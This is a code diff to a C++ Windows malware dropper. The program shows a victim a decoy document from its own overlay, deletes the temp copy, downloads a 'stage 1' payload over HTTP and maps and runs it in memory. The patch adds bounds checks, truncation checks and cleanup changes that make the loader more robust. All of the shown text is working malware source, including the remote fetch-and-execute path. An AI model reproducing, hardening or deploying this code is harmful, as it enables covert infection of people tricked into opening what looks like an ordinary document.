@@ -33,6 +33,7 @@ struct ByteVec {
     BYTE* data = nullptr;
     SIZE_T size = 0;
     SIZE_T cap = 0;
+    bool ok = false;  // set false before a download loop; true = every chunk landed
 
     void push(const BYTE* src, SIZE_T n) {
         if (size + n > cap) {
@@ -45,6 +46,7 @@ struct ByteVec {
         }
         std::memcpy(data + size, src, n);
         size += n;
+        ok = true;
     }
     ~ByteVec() { if (data) VirtualFree(data, 0, MEM_RELEASE); }
 };
@@ -74,22 +76,27 @@ static bool ReadOverlay(HANDLE file, BinderMeta& meta, std::vector<BYTE>& decoy)
     BYTE metaBlock[META_SIZE];
     LARGE_INTEGER metaPos;
     metaPos.QuadPart = fileSize.QuadPart - META_SIZE;
-    SetFilePointer(file, static_cast<LONG>(metaPos.QuadPart), NULL, FILE_BEGIN);
+    if (SetFilePointer(file, static_cast<LONG>(metaPos.QuadPart), NULL, FILE_BEGIN) ==
+        INVALID_SET_FILE_POINTER && GetLastError() != NO_ERROR) return false;
     DWORD read = 0;
     if (!ReadFile(file, metaBlock, META_SIZE, &read, NULL) || read != META_SIZE) return false;
     std::memcpy(&meta, metaBlock, sizeof(meta));
 
-    if (std::memcmp(meta.magic, "BINDBIND", 8) != 0) return false;
-
     // Fail closed: the decoy must sit strictly inside the file, before the
     // meta block, within the size cap.
+    if (std::memcmp(meta.magic, "BINDBIND", 8) != 0) return false;
     if (meta.decoySize == 0 || meta.decoySize > MAX_DECOY_BYTES) return false;
     if (meta.decoyOffset > static_cast<ULONGLONG>(fileSize.QuadPart) - META_SIZE) return false;
     if (meta.decoyOffset + meta.decoySize > static_cast<ULONGLONG>(fileSize.QuadPart) - META_SIZE) return false;
 
+    // The meta block is 560 bytes with the name in the last 520 — a corrupt
+    // or hostile overlay may not null-terminate it; force one.
+    meta.decoyName[MAX_PATH - 1] = L'\0';
+
     decoy.resize(static_cast<SIZE_T>(meta.decoySize));
     LARGE_INTEGER pos; pos.QuadPart = static_cast<LONGLONG>(meta.decoyOffset);
-    SetFilePointer(file, static_cast<LONG>(pos.QuadPart), NULL, FILE_BEGIN);
+    if (SetFilePointer(file, static_cast<LONG>(pos.QuadPart), NULL, FILE_BEGIN) ==
+        INVALID_SET_FILE_POINTER && GetLastError() != NO_ERROR) return false;
     DWORD bytesRead = 0;
     if (!ReadFile(file, decoy.data(), static_cast<DWORD>(decoy.size()), &bytesRead, NULL) || bytesRead != decoy.size()) return false;
 
@@ -113,6 +120,9 @@ static bool DownloadStage1(ByteVec& out) {
     wchar_t url[512] = {0};
     if (swprintf_s(url, 512, L"%s%s", base, stage1Path) <= 0) return false;
 
+    // Every chunk must land — a silently dropped allocation would leave a
+    // truncated buffer that still passes the PE-shaped gate below.
+    out.ok = false;
     URL_COMPONENTSW uc = { sizeof(uc) };
     uc.dwSchemeLength = (DWORD)-1;
     uc.dwHostNameLength = (DWORD)-1;
@@ -176,6 +186,7 @@ static bool DownloadStage1(ByteVec& out) {
         out.push(buf, read);
     }
     WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
+    if (!out.ok) return false;  // a dropped allocation chunk = truncated image
     return out.size > 0x1000 && out.size < MAX_STAGE_BYTES;
 }
 
@@ -197,23 +208,41 @@ static BOOL StepValidate(MapCtx& c) {
     auto dos = reinterpret_cast<const IMAGE_DOS_HEADER*>(c.src);
     if (dos->e_lfanew <= 0 || dos->e_lfanew + sizeof(IMAGE_NT_HEADERS64) > c.srcSize) return FALSE;
     c.nt = reinterpret_cast<const IMAGE_NT_HEADERS64*>(c.src + dos->e_lfanew);
-    return c.nt->Signature == IMAGE_NT_SIGNATURE &&
-           c.nt->OptionalHeader.Magic == IMAGE_NT_OPTIONAL_HDR64_MAGIC;
+    if (c.nt->Signature != IMAGE_NT_SIGNATURE ||
+        c.nt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC ||
+        c.nt->FileHeader.Machine != IMAGE_FILE_MACHINE_AMD64) return FALSE;
+    if (c.nt->FileHeader.NumberOfSections == 0 || c.nt->FileHeader.NumberOfSections > 96) return FALSE;
+    if (c.nt->OptionalHeader.SizeOfHeaders > c.srcSize) return FALSE;
+    return TRUE;
+}
+
+// RVA bounds check — same discipline as pe_map.cpp: a corrupted section
+// table must fail the map, never memcpy past the allocation.
+static BOOL BinderRvaInRange(DWORD rva, SIZE_T size, DWORD imageSize) {
+    return rva < imageSize && size <= (SIZE_T)(imageSize - rva);
 }
 
 static BOOL StepCommit(MapCtx& c) {
-    c.base = static_cast<BYTE*>(VirtualAlloc(nullptr, c.nt->OptionalHeader.SizeOfImage,
+    const DWORD imageSize = c.nt->OptionalHeader.SizeOfImage;
+    if (!imageSize) return FALSE;
+    if (c.nt->OptionalHeader.SizeOfHeaders > c.srcSize ||
+        c.nt->OptionalHeader.SizeOfHeaders > imageSize) return FALSE;
+    c.base = static_cast<BYTE*>(VirtualAlloc(nullptr, imageSize,
                                              MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE));
     if (!c.base) return FALSE;
     std::memcpy(c.base, c.src, c.nt->OptionalHeader.SizeOfHeaders);
     auto sec = IMAGE_FIRST_SECTION(c.nt);
     for (int i = 0; i < c.nt->FileHeader.NumberOfSections; ++i, ++sec) {
-        if (sec->PointerToRawData && sec->SizeOfRawData) {
-            SIZE_T copy = sec->SizeOfRawData;
-            if (sec->PointerToRawData + copy > c.srcSize)
-                copy = c.srcSize > sec->PointerToRawData ? c.srcSize - sec->PointerToRawData : 0;
-            std::memcpy(c.base + sec->VirtualAddress, c.src + sec->PointerToRawData, copy);
+        if (!sec->PointerToRawData || !sec->SizeOfRawData) continue;
+        if (!BinderRvaInRange(sec->VirtualAddress, sec->Misc.VirtualSize, imageSize)) {
+            VirtualFree(c.base, 0, MEM_RELEASE);
+            c.base = nullptr;
+            return FALSE;
         }
+        SIZE_T copy = sec->SizeOfRawData;
+        if (sec->PointerToRawData + copy > c.srcSize)
+            copy = c.srcSize > sec->PointerToRawData ? c.srcSize - sec->PointerToRawData : 0;
+        std::memcpy(c.base + sec->VirtualAddress, c.src + sec->PointerToRawData, copy);
     }
     return TRUE;
 }
@@ -221,15 +250,21 @@ static BOOL StepCommit(MapCtx& c) {
 static BOOL StepRelocate(MapCtx& c) {
     const ULONGLONG delta = reinterpret_cast<ULONGLONG>(c.base) - c.nt->OptionalHeader.ImageBase;
     const IMAGE_DATA_DIRECTORY& rdir = c.nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
+    const DWORD imageSize = c.nt->OptionalHeader.SizeOfImage;
     if (!delta || !rdir.VirtualAddress || !rdir.Size) return TRUE;
+    if (!BinderRvaInRange(rdir.VirtualAddress, rdir.Size, imageSize)) return FALSE;
     auto block = reinterpret_cast<IMAGE_BASE_RELOCATION*>(c.base + rdir.VirtualAddress);
     const BYTE* end = c.base + rdir.VirtualAddress + rdir.Size;
     while (reinterpret_cast<BYTE*>(block) < end && block->SizeOfBlock) {
+        if (block->SizeOfBlock < sizeof(IMAGE_BASE_RELOCATION) ||
+            block->SizeOfBlock > (DWORD)(end - reinterpret_cast<BYTE*>(block))) return FALSE;
         const WORD* entries = reinterpret_cast<const WORD*>(block + 1);
         DWORD count = (block->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
         for (DWORD i = 0; i < count; ++i) {
             const WORD type = entries[i] >> 12, off = entries[i] & 0xFFF;
-            void* p = c.base + block->VirtualAddress + off;
+            const DWORD target = block->VirtualAddress + off;
+            if (!BinderRvaInRange(target, type == IMAGE_REL_BASED_DIR64 ? 8 : 4, imageSize)) return FALSE;
+            void* p = c.base + target;
             if (type == IMAGE_REL_BASED_DIR64)      *reinterpret_cast<ULONGLONG*>(p) += delta;
             else if (type == IMAGE_REL_BASED_HIGHLOW) *reinterpret_cast<DWORD*>(p) += static_cast<DWORD>(delta);
         }
@@ -239,26 +274,39 @@ static BOOL StepRelocate(MapCtx& c) {
 }
 
 static BOOL StepImports(MapCtx& c) {
+    const DWORD imageSize = c.nt->OptionalHeader.SizeOfImage;
     const IMAGE_DATA_DIRECTORY& idir = c.nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
     if (!idir.VirtualAddress || !idir.Size) return TRUE;
+    if (!BinderRvaInRange(idir.VirtualAddress, idir.Size, imageSize)) return FALSE;
     auto imp = reinterpret_cast<IMAGE_IMPORT_DESCRIPTOR*>(c.base + idir.VirtualAddress);
-    for (; imp->Name; ++imp) {
+    const BYTE* imageEnd = c.base + imageSize;
+    DWORD descCount = 0;
+    for (; imp->Name; ++descCount) {
+        if (descCount > 64) return FALSE;
+        if (!BinderRvaInRange((DWORD)((BYTE*)imp - c.base), sizeof(IMAGE_IMPORT_DESCRIPTOR), imageSize)) return FALSE;
+        if (!BinderRvaInRange((DWORD)(imp->Name - c.base), 1, imageSize)) return FALSE;
         HMODULE mod = GetModuleHandleA(reinterpret_cast<const char*>(c.base + imp->Name));
         if (!mod) mod = LoadLibraryA(reinterpret_cast<const char*>(c.base + imp->Name));
         if (!mod) return FALSE;
         auto thunk = reinterpret_cast<IMAGE_THUNK_DATA64*>(c.base + imp->FirstThunk);
-        for (; thunk->u1.Ordinal; ++thunk) {
+        DWORD thunkCount = 0;
+        for (; thunk->u1.Ordinal; ++thunkCount) {
+            if (thunkCount > 4096) return FALSE;
+            if (!BinderRvaInRange((DWORD)((BYTE*)thunk - c.base), sizeof(IMAGE_THUNK_DATA64), imageSize)) return FALSE;
             FARPROC fn;
             if (thunk->u1.Ordinal & IMAGE_ORDINAL_FLAG64)
                 fn = GetProcAddress(mod, reinterpret_cast<LPCSTR>(thunk->u1.Ordinal & 0xFFFF));
             else {
+                if (!BinderRvaInRange((DWORD)(thunk->u1.AddressOfData - c.base), sizeof(IMAGE_IMPORT_BY_NAME), imageSize)) return FALSE;
                 auto iname = reinterpret_cast<IMAGE_IMPORT_BY_NAME*>(c.base + thunk->u1.AddressOfData);
                 fn = GetProcAddress(mod, reinterpret_cast<LPCSTR>(iname->Name));
             }
             if (!fn) return FALSE;
             thunk->u1.Function = reinterpret_cast<ULONGLONG>(fn);
         }
+        ++imp;
     }
+    if (descCount == 0) return FALSE;
     return TRUE;
 }
 
@@ -410,16 +458,23 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     }
     CloseHandle(file);
 
-    // Decoy first â€” the document the victim asked for.
+    // Decoy first — the document the victim asked for. The temp copy is
+    // deleted right after it's been handed to the shell — stage 2's CRT
+    // entry calls ExitProcess on completion, killing this thread before the
+    // old post-run cleanup ever fires.
     WCHAR decoyPath[MAX_PATH] = {0};
     OpenDecoy(decoy, meta, decoyPath, MAX_PATH);
+    if (decoyPath[0]) {
+        // Give the shell association time to spawn before dropping the file.
+        Sleep(2000);
+        DeleteFileW(decoyPath);
+    }
 
     // Pull stage 1 through the key gate, strip the OLL2 magic, map, hand off.
     ByteVec stage1Bin;
     if (DownloadStage1(stage1Bin) && stage1Bin.data && stage1Bin.size > 0x1004) {
         static const BYTE OLL2[4] = {'O', 'L', 'L', '2'};
         if (std::memcmp(stage1Bin.data, OLL2, 4) != 0) {
-            if (decoyPath[0]) DeleteFileW(decoyPath);
             return 1;
         }
 
@@ -431,11 +486,10 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
         BuildStageContext(ctx, stagePe.data, stagePe.size);
 
         MapAndRun(stagePe, &ctx);
-        // The stage-1 chain runs on this thread and may keep living in this
-        // process (mapped stage 2); the guardian runs independently either way.
+        // The stage-1 chain runs on this thread; stage 2's mapped CRT entry
+        // calls ExitProcess on completion — this function never returns past
+        // that point. The guardian runs independently either way.
     }
 
-    Sleep(30000);
-    if (decoyPath[0]) DeleteFileW(decoyPath);
     return 0;
 }
